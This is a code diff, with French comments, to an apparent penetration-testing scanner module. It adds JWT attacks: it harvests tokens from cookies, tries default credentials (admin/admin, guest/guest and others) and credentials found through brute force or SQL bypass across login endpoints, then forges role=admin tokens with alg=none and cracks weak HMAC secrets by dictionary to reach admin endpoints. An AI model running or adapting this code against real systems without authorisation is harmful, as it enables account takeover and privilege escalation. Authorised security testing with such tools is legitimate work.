@@ -33,6 +33,26 @@ from core.http import HttpClient
 from core.module_base import AttackModule, Severity
 from core.taxonomy import vuln, info
 
+def _is_jwt(value: str) -> bool:
+    """Vrai si la valeur ressemble à un JWT (3 parties, en-tête JSON avec alg)."""
+    if not isinstance(value, str) or value.count(".") != 2:
+        return False
+    head = value.split(".")[0]
+    try:
+        data = base64.urlsafe_b64decode(head + "=" * (-len(head) % 4))
+        return b'"alg"' in data or b"'alg'" in data
+    except Exception:
+        return False
+
+
+def _find_jwt(text: str) -> str:
+    """Extrait le premier JWT d'un corps de réponse (JSON, HTML...)."""
+    for m in re.findall(r"eyJ[\w-]+\.[\w-]+\.[\w-]*", text or ""):
+        if _is_jwt(m):
+            return m
+    return ""
+
+
 SECURITY_HEADERS = {
     "x-frame-options": ("missing_header", "Protège du clickjacking (ou via CSP frame-ancestors)."),
     "x-content-type-options": ("missing_header", "Empêche le MIME sniffing (doit valoir nosniff)."),
@@ -64,7 +84,7 @@ class OwaspScanner(AttackModule):
             findings += self._access_control(ctx, client, base)
             findings += self._redirect_ssrf(client, base)
             findings += self._business_logic(ctx, client, base)
-            findings += self._jwt(client, base)
+            findings += self._jwt(client, base, ctx)
         return findings
 
     # ----------------------- A02 / A07 --------------------------------
@@ -248,13 +268,43 @@ class OwaspScanner(AttackModule):
         return []
 
     # ----------------------- A04 (JWT) --------------------------------
-    def _jwt(self, client, base):
+    def _harvest_jwt(self, ctx, client, base):
+        """
+        Récupère un JWT SANS rien coder en dur sur la cible :
+          1. un cookie déjà vu qui ressemble à un JWT (eyJ...)
+          2. en s'authentifiant sur des endpoints de login candidats avec les
+             identifiants trouvés par la chaîne (brute_force / bypass SQL),
+             complétés par quelques identifiants par défaut courants.
+        """
+        # 1) cookies déjà collectés
+        for store in [client.cookies] + [c.get("cookies", {}) for c in ctx.credentials]:
+            for v in store.values():
+                if _is_jwt(v):
+                    return v
+        # 2) login sur endpoints candidats
+        creds = [(c["username"], c["password"]) for c in ctx.credentials
+                 if c.get("password") and not c["password"].startswith("(")]
+        creds += [("admin", "admin"), ("guest", "guest"), ("test", "test"),
+                  ("user", "user"), ("demo", "demo")]
+        endpoints = ["/api/token", "/api/login", "/api/auth", "/auth/login",
+                     "/login", "/oauth/token", "/api/authenticate"]
+        for ep in endpoints:
+            for user, pwd in creds:
+                for as_json in (True, False):
+                    body = {"username": user, "password": pwd}
+                    r = client.post(base + ep, json=body) if as_json \
+                        else client.post(base + ep, data=body)
+                    if r.status == 0:
+                        break           # endpoint inexistant : inutile d'insister
+                    tok = _find_jwt(r.text) or next(
+                        (v for v in client.cookies.values() if _is_jwt(v)), "")
+                    if tok:
+                        return tok
+        return ""
+
+    def _jwt(self, client, base, ctx=None):
         out = []
-        r = client.post(base + "/api/token", json={"username": "alice", "password": "password1"})
-        tok = ""
-        if r.status == 200:
-            m = re.search(r'"token"\s*:\s*"([^"]+)"', r.text)
-            tok = m.group(1) if m else ""
+        tok = self._harvest_jwt(ctx, client, base) if ctx else ""
         if not tok or tok.count(".") != 2:
             return out
         h, p, s = tok.split(".")
@@ -266,31 +316,45 @@ class OwaspScanner(AttackModule):
             return base64.urlsafe_b64encode(b).rstrip(b"=").decode()
 
         import json
-        payload = json.loads(dec(p))
+        try:
+            payload = json.loads(dec(p))
+        except Exception:
+            return out
+        admin_eps = ["/api/admin/stats", "/api/admin", "/admin/api", "/api/admin/users"]
+        def hit_admin(forged):
+            """Essaie le jeton forgé sur les endpoints admin candidats."""
+            for ep in admin_eps:
+                r = client.get(base + ep, headers={"Authorization": "Bearer " + forged})
+                if r.status == 200 and "admin only" not in r.text.lower():
+                    return ep, r
+            return None, None
+
         # 1) alg=none
         payload_admin = dict(payload, role="admin")
         none_tok = enc(json.dumps({"alg": "none", "typ": "JWT"}).encode()) + "." + enc(json.dumps(payload_admin).encode()) + "."
-        rn = client.get(base + "/api/admin/stats", headers={"Authorization": "Bearer " + none_tok})
-        if rn.status == 200:
+        ep, rn = hit_admin(none_tok)
+        if ep:
             out.append(vuln("jwt_none", "JWT : algorithme « none » accepté",
                             description="Le serveur accepte un JWT dont l'en-tête indique alg=none (signature "
                                         "absente) : on forge un jeton avec role=admin et on accède aux fonctions "
                                         "d'administration (A04, CWE-347).",
-                            evidence=f"Jeton forgé (alg=none, role=admin) accepté -> {rn.status}\n{rn.text[:160]}",
-                            url=base + "/api/admin/stats"))
+                            evidence=f"Jeton forgé (alg=none, role=admin) accepté sur {ep} -> {rn.status}\n{rn.text[:160]}",
+                            url=base + ep))
         # 2) secret faible (HMAC brute force)
         import hashlib, hmac
-        for secret in ("secret", "password", "123456", "changeme", "jwt", "key", "admin", "test", "supersecret"):
+        for secret in ("secret", "password", "123456", "changeme", "jwt", "key", "admin",
+                       "test", "supersecret", "secretkey", "jwtsecret", "s3cr3t", "password123"):
             sig = enc(hmac.new(secret.encode(), f"{h}.{p}".encode(), hashlib.sha256).digest())
             if hmac.compare_digest(sig, s):
                 forged_payload = enc(json.dumps(dict(payload, role="admin")).encode())
                 forged_sig = enc(hmac.new(secret.encode(), f"{h}.{forged_payload}".encode(), hashlib.sha256).digest())
                 forged = f"{h}.{forged_payload}.{forged_sig}"
-                rf = client.get(base + "/api/admin/stats", headers={"Authorization": "Bearer " + forged})
+                ep2, rf = hit_admin(forged)
                 out.append(vuln("jwt_weak_secret", f"JWT signé avec un secret faible (« {secret} »)",
                                 description="La clé HMAC du JWT a été retrouvée par dictionnaire : on peut forger "
                                             "n'importe quel jeton, dont un jeton administrateur valide.",
-                                evidence=f"Secret trouvé : « {secret} »\nJeton admin forgé -> {rf.status} {rf.text[:140]}",
+                                evidence=f"Secret trouvé : « {secret} »\nJeton admin forgé -> "
+                                         f"{(ep2 + ' ' + str(rf.status) + ' ' + rf.text[:120]) if ep2 else 'signature valide'}",
                                 url=base))
                 break
         return out
